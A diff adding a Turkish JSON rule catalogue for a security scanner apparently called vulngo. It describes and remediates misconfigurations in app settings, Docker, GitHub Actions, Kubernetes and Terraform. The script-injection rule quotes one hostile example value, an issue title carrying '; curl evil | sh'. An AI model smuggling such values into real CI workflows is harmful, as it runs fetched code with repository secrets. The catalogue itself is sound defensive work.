@@ -1,0 +1,159 @@
+{
+ "rules": {
+  "config.debug-enabled": {
+   "title": "Canlı ortam yapılandırmasında debug modu açık",
+   "description": "Yayına giden yapılandırmada debug modu açık: Django DEBUG = True, Laravel APP_DEBUG=true, Flask debug=True (Werkzeug hata ayıklayıcısı saldırganın gönderdiği her kodu çalıştırır), Rails consider_all_requests_local, ASP.NET'in geliştirici hata sayfası. Hatalar kaynak kodu, ayarları ve sırları gösterir.",
+   "remediation": "Debug bayrağını canlı ortamda false olan bir ortam değişkeninden okuyun (DEBUG = os.environ.get('DEBUG') == '1', APP_DEBUG=false; app.run(debug=True) asla geliştirme dışında)."
+  },
+  "config.node-env": {
+   "title": "Node uygulaması canlı ortam modunda çalıştırılmıyor",
+   "description": "Container veya başlangıç betiği uygulamayı NODE_ENV=production olmadan çalıştırıyor ya da bir geliştirme sunucusu çalıştırıyor (next dev, nodemon, vite, ts-node-dev). Express o zaman stack trace basar, framework'ler optimizasyonları atlar ve geliştirme sunucuları yavaştır ve hata ayıklama uç noktaları açar.",
+   "remediation": "Dockerfile'da (veya sunucuda) ENV NODE_ENV=production ayarlayın ve canlı derlemeyi başlatın (next start, node dist/server.js)."
+  },
+  "config.db-tls-disabled": {
+   "title": "TLS'siz veritabanı bağlantısı",
+   "description": "Uzak bir veritabanına bağlantı şifrelemeyi kapatıyor (sslmode=disable, ssl: false, useSSL=false, tls=false). Şifreler ve her sorgu ağ üzerinden düz metin olarak gider.",
+   "remediation": "Uzak veritabanları için TLS zorunlu kılın (sslmode=require veya verify-full, ssl: true); yönetilen veritabanları bunu hazır destekler."
+  },
+  "config.tls-verify-disabled": {
+   "title": "TLS sertifika doğrulaması kapatılmış",
+   "description": "Kod sertifika doğrulamasını kapatıyor (rejectUnauthorized: false, NODE_TLS_REJECT_UNAUTHORIZED=0, verify=False, InsecureSkipVerify: true). Ağ yolundaki herkes veritabanının, ödeme sağlayıcısının veya API'nin kılığına girip trafiği okuyabilir veya değiştirebilir.",
+   "remediation": "Bu ayarı kaldırın; özel bir CA kullanılıyorsa onun sertifikasını güven deposuna ekleyin (ca seçeneği, REQUESTS_CA_BUNDLE, RootCAs)."
+  },
+  "config.cors-credentials": {
+   "title": "CORS kimlik bilgileriyle her origin'e izin veriyor",
+   "description": "CORS yapılandırması her origin'i kabul ediyor (ya da isteğin Origin'ini yansıtıyor) ve kimlik bilgilerine izin veriyor. Herhangi bir web sitesi, oturum açmış kullanıcıların verilerini onların çerezleriyle API'nizden okuyabilir.",
+   "remediation": "API'yi kimlik bilgileriyle çağırabilecek origin'leri tek tek listeleyin; * veya origin: true'yu asla kimlik bilgileriyle birleştirmeyin."
+  },
+  "config.cors-any-origin": {
+   "title": "CORS her origin'e izin veriyor",
+   "description": "API kimlik bilgisi olmadan her origin'den gelen isteklere izin veriyor. Herkese açık bir API için sorun değil, ama ağ konumuna dayanan ya da başka bir kimlik doğrulamayla özel veri döndüren uç noktalar için sorun.",
+   "remediation": "API'nin herkese açık olması gerektiğini doğrulayın; aksi halde izin verilen origin'leri listeleyin."
+  },
+  "config.no-security-headers": {
+   "title": "Kodda güvenlik başlıkları ayarlanmamış",
+   "description": "Uygulama hiçbir güvenlik başlığı ayarlamıyor (Express'te helmet yok, next.config'te headers() yok, Django'da SecurityMiddleware eksik veya HSTS ayarlı değil). Web sunucusu veya CDN eklemiyorsa sitenin CSP, clickjacking veya HSTS koruması yoktur.",
+   "remediation": "Express'te helmet(), next.config.js'te bir headers() bloğu, Django'da SECURE_HSTS_SECONDS ile SecurityMiddleware ekleyin ya da başlıkları web sunucusunda ayarlayın."
+  },
+  "config.payment-test-mode": {
+   "title": "Ödeme sağlayıcısı kodda test moduna ayarlanmış",
+   "description": "Kod bir ödeme sandbox'ını sabit yazıyor (iyzico sandbox URL'si, PayTR test_mode=1, bir PayPal veya Square sandbox'ı) ya da bir canlı ortam dosyası test anahtarları tutuyor; canlı ortam gerçek ödeme almaz.",
+   "remediation": "Ödeme ortamını ve anahtarlarını canlıda canlı değerlerle ortam değişkenlerinden okuyun ve sandbox ayarlarını yalnızca geliştirme yapılandırmasında tutun."
+  },
+  "docker.root-user": {
+   "title": "Container root olarak çalışıyor",
+   "description": "İmajın son aşamasında USER talimatı yok; uygulama container içinde root olarak çalışıyor. Bir kod çalıştırma hatası saldırgana root verir; bu da container'dan kaçmayı ve bağlanmış dosyalarla oynamayı çok kolaylaştırır.",
+   "remediation": "Yetkisiz bir kullanıcı oluşturup Dockerfile'ın sonunda ona geçin (resmî Node imajlarında USER node, USER 1000:1000 ya da distroless bir :nonroot temel imaj)."
+  },
+  "docker.unpinned-image": {
+   "title": "Sürüm etiketi olmayan temel imaj",
+   "description": "FROM :latest ya da etiketsiz kullanıyor; her derleme farklı bir temel imaj çekebilir: derlemeler tekrarlanabilir olmaktan çıkar ve bozuk veya ele geçirilmiş bir üst imaj kimse fark etmeden yayına gider.",
+   "remediation": "Temel imajı bir sürüme (node:20.11-alpine) veya bir digest'e (@sha256:...) sabitleyin ve bilerek güncelleyin."
+  },
+  "docker.secret-in-image": {
+   "title": "Sırlar imajın içine gömülmüş",
+   "description": "Dockerfile .env dosyalarını imaja kopyalıyor ya da şifreleri ve anahtarları ENV/ARG ile ayarlıyor. İmajı çekebilen herkes (registry, CI önbelleği, bir sunucu yedeği) onları docker history ile ya da bir katmanı açarak okuyabilir.",
+   "remediation": "Sırları çalışma zamanında verin (orkestratörden ortam değişkenleri, Docker secrets, RUN --mount=type=secret ile derleme sırları) ve .env'i .dockerignore'a ekleyin."
+  },
+  "docker.no-dockerignore": {
+   "title": "Derleme bağlamı .env ve .git içerebilir",
+   "description": "Dockerfile bütün klasörü kopyalıyor (COPY . .) ama .env dosyalarını ve .git'i hariç tutan bir .dockerignore yok; yerel sırlar ve bütün git geçmişi imaja girebilir.",
+   "remediation": "En az .env*, .git, node_modules ve diğer yerel dosyaları içeren bir .dockerignore ekleyin."
+  },
+  "docker.db-port-exposed": {
+   "title": "Veritabanı portu tüm arayüzlerde yayında",
+   "description": "docker-compose bir veritabanı veya önbellek portunu (\"5432:5432\") her ağ arayüzünde yayınlıyor. Bir sunucuda Docker, ufw veya firewalld portu engellese bile onu internete açar ve botlar dakikalar içinde varsayılan şifreleri dener.",
+   "remediation": "Veritabanı portlarını yayınlamayın; uygulama veritabanına compose ağı üzerinden servis adıyla ulaşır. Sunucudan erişmeniz gerekiyorsa localhost'a bağlayın: \"127.0.0.1:5432:5432\"."
+  },
+  "docker.default-password": {
+   "title": "Varsayılan şifreli veritabanı",
+   "description": "Bir compose servisi bilinen bir veritabanı şifresi ayarlıyor (postgres, root, password, example, ...). Yayındaki bir portla birleşince bu, veritabanlarının silinip fidye için tutulmasının en yaygın yoludur.",
+   "remediation": "Commit edilmeyen bir ortam dosyasından uzun, rastgele bir şifre kullanın ve portu yayınlamayın."
+  },
+  "docker.privileged": {
+   "title": "Sunucu düzeyinde yetkili container",
+   "description": "Bir servis privileged çalışıyor ya da Docker soketini bağlıyor. O container'ı ele geçiren, sunucuyu ve üzerindeki diğer tüm container'ları kontrol eder.",
+   "remediation": "privileged: true'yu ve /var/run/docker.sock bağlantısını kaldırın; yalnızca servisin ihtiyaç duyduğu belirli yetkiyi veya cihazı verin."
+  },
+  "infra.gha-pwn-request": {
+   "title": "Workflow pull request kodunu sırlarla çalıştırıyor",
+   "description": "pull_request_target ile tetiklenen bir GitHub Actions workflow'u, pull request'in kendi kodunu checkout ediyor. pull_request_target deponun sırları ve yazma token'ıyla çalışır; fork'tan pull request açan herkes onları çalan kod çalıştırabilir.",
+   "remediation": "Pull request kodunu derlemek ve test etmek için pull_request tetikleyicisini kullanın; pull_request_target'ı katkı kodunu hiç checkout etmeyen veya çalıştırmayan işler için tutun ya da bir bakımcının koyduğu etiketin arkasına alın."
+  },
+  "infra.gha-script-injection": {
+   "title": "Güvenilmeyen metin workflow betiğine ekleniyor",
+   "description": "Bir run adımı herkesin yazabileceği metni (issue veya pull request başlığı ve gövdesi, yorumlar, dal adları, commit mesajları) ${{ ... }} ile ekliyor. Metin kabuk betiğinin parçası olur: \"; curl evil | sh\" gibi bir başlık, CI'ınızda sırlarıyla birlikte komut çalıştırır.",
+   "remediation": "Değeri bir ortam değişkeniyle geçirin (env: TITLE: ${{ github.event.issue.title }}) ve betikte \"$TITLE\" kullanın."
+  },
+  "infra.gha-unpinned-action": {
+   "title": "Üçüncü taraf action'lar bir commit'e sabitlenmemiş",
+   "description": "Workflow'lar üçüncü taraf action'ları etiket veya dal ile kullanıyor (@v3, @main). Action'ın deposu ele geçirilirse etiket, sırlarınızla çalışan zararlı koda taşınabilir; 2025'te tj-actions/changed-files'ta olduğu gibi.",
+   "remediation": "Üçüncü taraf action'ları tam bir commit SHA'sına sabitleyin (uses: owner/action@<40 karakterli sha> # v3.1.0) ve Dependabot veya Renovate'in güncellemesine bırakın."
+  },
+  "infra.gha-secret-echo": {
+   "title": "Workflow'da sır yazdırılıyor",
+   "description": "Bir run adımı bir sırrı ekrana yazdırıyor. GitHub loglarda birebir eşleşmeleri maskeler, ama her dönüşüm (base64, bir alt dize, JSON) açık metin olarak basılır ve herkese açık depoların logları herkese açıktır.",
+   "remediation": "Sırları asla yazdırmayın; onları ihtiyaç duyan komuta ortam değişkeni olarak verin."
+  },
+  "infra.gha-permissions": {
+   "title": "Workflow token yetkileri kısıtlanmamış",
+   "description": "Workflow permissions: ayarlamıyor; GITHUB_TOKEN deponun varsayılanını alıyor, bu da eski depolarda okuma-yazmadır.",
+   "remediation": "Workflow'un başına permissions: contents: read ekleyin ve yalnızca gereken işlerde iş bazında daha fazlasını verin."
+  },
+  "infra.k8s-privileged": {
+   "title": "Sunucu düzeyinde erişimi olan Kubernetes iş yükü",
+   "description": "Bir pod privileged çalışıyor, yetki yükseltebiliyor, güçlü capability'ler ekliyor ya da sunucunun ağını, işlem ad alanını veya dosya sistemini kullanıyor. O container'ın ele geçirilmesi, node'un ve üzerindeki diğer iş yüklerinin ele geçirilmesi demektir.",
+   "remediation": "privileged, hostNetwork, hostPID ve hostPath'i kaldırın; allowPrivilegeEscalation: false ayarlayın ve tüm capability'leri düşürün."
+  },
+  "infra.k8s-root": {
+   "title": "Kubernetes iş yükü root olarak çalışabilir",
+   "description": "İş yükü root olmayan bir kullanıcı zorunlu kılmıyor (runAsNonRoot: true) ya da açıkça kullanıcı 0 olarak çalışıyor.",
+   "remediation": "Pod veya her container için securityContext: runAsNonRoot: true ve sıfırdan farklı bir runAsUser ayarlayın."
+  },
+  "infra.k8s-no-limits": {
+   "title": "Kaynak sınırı olmayan Kubernetes iş yükü",
+   "description": "Container'ların CPU ve bellek sınırı yok; hatalı davranan veya saldırıya uğrayan tek bir servis node'daki her şeyi kaynaksız bırakabilir.",
+   "remediation": "Her container için resources.requests ve resources.limits ayarlayın."
+  },
+  "infra.k8s-secret-committed": {
+   "title": "Kubernetes Secret'ı depoya commit edilmiş",
+   "description": "Değerleri olan bir Secret manifest'i commit edilmiş. data: içindeki base64 bir kodlamadır, şifreleme değil: depoya erişimi olan herkes değerleri okur.",
+   "remediation": "Değerleri kaldırın, değiştirin ve Sealed Secrets, SOPS, External Secrets ya da bulutunuzun sır yöneticisini kullanın."
+  },
+  "infra.tf-public-bucket": {
+   "title": "Depolama bucket'ı herkese açık yapılmış",
+   "description": "Terraform bir S3 veya Cloud Storage bucket'ını herkese açık yapıyor (public-read ACL, public access block kapalı, allUsers). İçindeki yüklemeler, yedekler ve dışa aktarımlar herkes tarafından listelenip indirilebilir.",
+   "remediation": "Bucket'ları public access block açık halde gizli tutun; herkese açık dosyaları origin access identity'li bir CDN üzerinden sunun."
+  },
+  "infra.tf-open-port": {
+   "title": "Yönetim veya veritabanı portu internete açık",
+   "description": "Bir security group veya güvenlik duvarı kuralı SSH, RDP veya bir veritabanı portunu 0.0.0.0/0'a açıyor. Botlar bu portlar için tüm interneti dakikalar içinde tarar.",
+   "remediation": "Bu portlara yalnızca bir VPN'den, bir bastion sunucusundan veya belirli ofis IP'lerinden izin verin ya da yönetilen bir erişim servisi kullanın (SSM Session Manager, IAP)."
+  },
+  "infra.tf-public-db": {
+   "title": "Yönetilen veritabanına internetten erişilebiliyor",
+   "description": "Yönetilen bir veritabanı publicly_accessible = true ile oluşturuluyor.",
+   "remediation": "publicly_accessible = false ayarlayın ve VPC içinden bağlanın."
+  },
+  "infra.tf-unencrypted": {
+   "title": "Şifrelemesiz oluşturulan depolama",
+   "description": "Bir veritabanı veya disk şifreleme kapalı olarak oluşturuluyor; anlık görüntüler ve yedekler de şifresiz olur.",
+   "remediation": "Durağan veri şifrelemesini açın (storage_encrypted = true, encrypted = true); büyük bulutlarda ücretsizdir."
+  },
+  "project.summary": {
+   "title": "Depo tarandı",
+   "description": "vulngo'nun depoda okudukları: dosyalar, diller ve framework'ler.",
+   "remediation": "Yapılacak bir şey yok."
+  },
+  "project.no-tests": {
+   "title": "Otomatik test yok",
+   "description": "Depoda test dosyası yok. Testler olmadan yayından önceki ve sonraki her değişiklik elle kontrol edilir ve gerilemeler kullanıcılara ulaşır.",
+   "remediation": "En azından kayıt, giriş, ödeme ve ana API rotaları için duman testleri ekleyin ve CI'da çalıştırın."
+  },
+  "project.no-ci": {
+   "title": "CI hattı yok",
+   "description": "Hiçbir sürekli entegrasyon yapılandırması bulunamadı (GitHub Actions, GitLab CI, CircleCI, Bitbucket Pipelines, Azure Pipelines, Jenkins...). Testler ve vulngo gibi kontroller ancak biri hatırlarsa çalışır.",
+   "remediation": "Her pull request'te testleri ve `vulngo repo . --fail-on high`'ı çalıştıran bir CI workflow'u ekleyin."
+  }
+ }
+}
